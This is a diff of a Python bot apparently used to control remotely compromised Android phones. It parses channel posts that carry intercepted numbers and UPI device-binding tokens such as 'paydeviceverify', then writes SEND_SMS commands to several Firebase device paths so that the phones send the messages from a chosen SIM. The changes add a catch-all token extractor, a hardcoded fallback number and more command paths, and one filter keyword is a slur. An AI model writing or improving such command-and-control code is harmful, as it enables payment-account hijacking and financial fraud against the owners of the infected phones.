@@ -195,8 +195,8 @@ def parse_sms_from_channel_text(text):
         return None, None
     t = str(text).replace("\r", "").strip()
 
-    # Ignore if text is already a bot status reply (e.g. QUEUED TO FIREBASE or Pushed to Firebase)
-    if "QUEUED TO FIREBASE" in t or "Pushed to Firebase" in t or "SENT TO FIREBASE" in t or "Parse fail" in t:
+    # Skip if text is already a bot status reply
+    if "QUEUED TO FIREBASE" in t or "Pushed to Firebase" in t or "SENT TO FIREBASE" in t or "SMS SENT SUCCESSFULLY" in t or "SMS Sent!" in t:
         return None, None
 
     cut = re.split(r'\n\s*(?:📋\s*)?One[\s-]?tap\s*copy\s*:', t, flags=re.I)[0]
@@ -204,7 +204,7 @@ def parse_sms_from_channel_text(text):
     num = None
     body = None
 
-    # Pattern 1: To (Tap to copy): ... Body (Tap to copy): ...
+    # 1. Search for explicit "To:" / "Target:" / "Number:" pattern
     m1_to = re.search(r'(?:To|Target|Number|Phone|Mobile|Receiver)(?:\s*\(Tap to copy\))?\s*[:=]?\s*\n?\s*([+\d][\d\s\-]{6,18})', cut, re.I)
     m1_body = re.search(r'(?:Body|Message|Msg|Text|SMS)(?:\s*\(Tap to copy\))?\s*[:=]?\s*\n?\s*([\s\S]+?)(?:\n\s*\n|\n📱|\n📋|\n⚡|\Z)', cut, re.I)
 
@@ -214,14 +214,14 @@ def parse_sms_from_channel_text(text):
         b_lines = []
         for line in b_raw.split("\n"):
             line_str = line.strip()
-            if re.match(r'^(?:To|Target|Number|Phone|Pushed|QUEUED|📱|⚡|📋)\b', line_str, re.I):
+            if re.match(r'^(?:To|Target|Number|Phone|Pushed|QUEUED|SMS|📱|⚡|📋)\b', line_str, re.I):
                 break
             b_lines.append(line_str)
         body = " ".join(b_lines).strip()
         if num and body:
             return num, body
 
-    # Pattern 2: Regex for "8356894086 | paydeviceverify..." or "8356894086 : paydeviceverify..."
+    # 2. Check "NUMBER | BODY" or "NUMBER : BODY"
     m2 = re.search(r'^\s*([+\d][\d\s\-]{6,18})\s*[|:=]\s*(.+)$', cut, re.M | re.S)
     if m2:
         n = re.sub(r'[^\d+]', '', m2.group(1))
@@ -229,13 +229,13 @@ def parse_sms_from_channel_text(text):
         if len(n) >= 8 and b:
             return n, b
 
-    # Pattern 3: Line-by-line fallback extraction
+    # 3. Check line by line
     lines = [l.strip() for l in cut.split("\n") if l.strip()]
     extracted_num = None
     extracted_body_lines = []
 
     for line in lines:
-        if re.match(r'^(?:QUEUED|Pushed|Intercepted|Forwarded|Master_upi|⚡|📱|📋)', line, re.I):
+        if re.match(r'^(?:QUEUED|Pushed|Intercepted|Forwarded|Master_upi|Madarchod|SMS|SENT|⚡|📱|📋)', line, re.I):
             continue
         num_m = re.search(r'^\+?(\d{8,15})$', line)
         if num_m and not extracted_num:
@@ -246,6 +246,20 @@ def parse_sms_from_channel_text(text):
     if extracted_num and extracted_body_lines:
         return extracted_num, " ".join(extracted_body_lines).strip()
 
+    # 4. Universal UPI/Token fallback (captures 'H B6B...', 'paydeviceverify...', base64/long token strings)
+    token_m = re.search(r'(H\s+[A-Za-z0-9+/=_\-\.]+|paydeviceverify\s+[A-Za-z0-9+/=_\-\.]+|[A-Za-z0-9+/=_\-\.]{25,})', cut)
+    if token_m:
+        body = token_m.group(1).strip()
+        any_num = re.search(r'(\+?\d{10,15})', cut)
+        if any_num:
+            num = re.sub(r'[^\d+]', '', any_num.group(1))
+        else:
+            cfg = load_config()
+            num = cfg.get("otpNumber") or cfg.get("target_number") or cfg.get("channel_target") or "8291119955"
+
+        if num and body:
+            return num, body
+
     return None, None
 
 
@@ -253,13 +267,35 @@ def parse_sms_from_channel_text(text):
 # FIREBASE MULTI-PATH WRITE (Fixes ACK Issues)
 # ------------------------------------------------------------
 def build_payload(num, body, sim, token):
+    # Map 1-indexed SIM (1 or 2) to 0-indexed Android simIndex (0 for SIM 1, 1 for SIM 2)
+    try:
+        s_int = int(sim)
+        sim_0_indexed = s_int - 1 if s_int >= 1 else 0
+    except:
+        sim_0_indexed = 0
+
     return {
         "id": token,
-        "to": num, "number": num, "phone": num, "mobile": num, "target": num,
-        "message": body, "msg": body, "text": body, "body": body,
-        "sim": sim, "sim_slot": sim, "simSlot": sim, "from": f"sim{sim}",
-        "action": "send_sms", "type": "send_sms",
-        "status": "pending", "timestamp": int(time.time() * 1000),
+        "type": "SEND_SMS",
+        "action": "SEND_SMS",
+        "command": "SEND_SMS",
+        "to": num,
+        "phone": num,
+        "number": num,
+        "mobile": num,
+        "target": num,
+        "message": body,
+        "msg": body,
+        "text": body,
+        "body": body,
+        "sim": sim_0_indexed,
+        "simIndex": sim_0_indexed,
+        "sim_index": sim_0_indexed,
+        "simSlot": sim_0_indexed,
+        "sim_slot": sim_0_indexed,
+        "from": f"sim{sim}",
+        "status": "pending",
+        "timestamp": int(time.time() * 1000),
     }
 
 
@@ -271,10 +307,9 @@ def dispatch_fast(dev, num, body, sim):
     token = secrets.token_hex(5)
     payload = build_payload(num, body, sim, token)
 
-    # Multi-path write to ensure phone gets command on ANY node
     paths_to_write = [
-        f"devices/{dev}/sendsms.json",
         f"devices/{dev}/commands.json",
+        f"devices/{dev}/sendsms.json",
         f"devices/{dev}/sms_to_send.json",
         f"commands/{dev}.json",
         f"send_sms/{dev}.json"
